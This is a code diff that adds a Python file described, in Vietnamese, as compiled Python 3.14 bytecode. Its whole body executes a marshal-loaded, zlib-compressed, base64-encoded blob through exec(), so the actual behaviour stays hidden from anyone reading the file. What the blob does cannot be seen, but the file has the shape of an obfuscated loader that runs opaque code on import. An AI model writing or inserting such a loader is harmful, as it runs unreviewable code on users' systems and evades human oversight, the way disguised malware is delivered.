@@ -1,0 +1,33 @@
+"""Bytecode Python 3.14 (bản biên dịch, chạy từ đây)."""
+import base64 as _b, marshal as _m, zlib as _z
+
+exec(_m.loads(_z.decompress(_b.b64decode("""
+eNplU81PE0EUn9mPbj8gSKiiIGEEP1KE9iCJ
+JJIS4kdaD6UuhhgFNtvutF2z3Wlmpmp78uBF
+LnjwgF48e+Nf4D8g4cQGo4nx4E2DCcaTM9tt
+QsIk896bmff1e+9NFZxaSo/B4weCvgYm4GAT
+mLAICwpXJqWsFFWuCq4WtYLO9fBOK8YKBjcK
+cR6fBKY+CszYKPDO8YSpTIOM0X3y2PU76OHq
+SglRbDuogb0Wpog1bIodVOkg3sCoQvgsalFS
+xYyhpu3bdUxnkU8cLIzqLuO0g2zf6d0wTF9g
+ms3AIGX7PuE2d4nPSuKslW3eyCiBuux3gvhK
+Sz7YXhVKVBFITWxVgkQhyDWwqSy8AcARd5fB
+I9iAJjQVUzW1nExf/ymLEmgt4ZeGYoxi3qZ+
+d7Dv/ZmItfEZiOixGqFNmzMZaipALa9dd32W
+qxNS97DVxJjnrOeM+DXXw9lWJxiwrCh/bFl0
+QFglxWZjYWInwIDp35K8u/dLsp2N8HQsQVTh
+qbbFeoj0490IUfn0a7TmI34j4vUQrwmnwThY
+V/paZe2s5RXp0Th7L6t0O4o0H/FpgMB6vK+x
+nuxLt5QYcHQZcRJMhFFdcEedAC7MaN27ZZsy
+MQrhiNQoaaIZWe6ZWUQoKhEfo5cN7KOmy5jr
+13NtX46RXfFwrml7suTYyZa6iTavzS3MMbcu
+OhHHfpU4QjsTCwyXWbLigSZrH+gesR0WJKQT
+i+NXPDBWVu9TSmiQXLO9Ng7lDKQSctjK6zQl
+G9+zkD7ohX6reh/lW2poe/Ht4nZ+K384NPJL
+UfX00dDIdneru3P1U/ZDdvfmTvZgLH8wtLQf
+X/p7NDDy/ul+Cv0BUE8HQl8V/B8bFq4+XlsG
+YA8ML59X99JQ0EwyMCzLIVXLCpKWVWuL0ZOz
+ItOi0iIwZKk8txINJ++0BGqqynfZyzBVmpBk
+UJIQSXyxSZy2h/N0PPoY7JIgIhEID8HmDzD1
+HaS+gItfATqJiZELTf8DQWH47A==
+"""))))
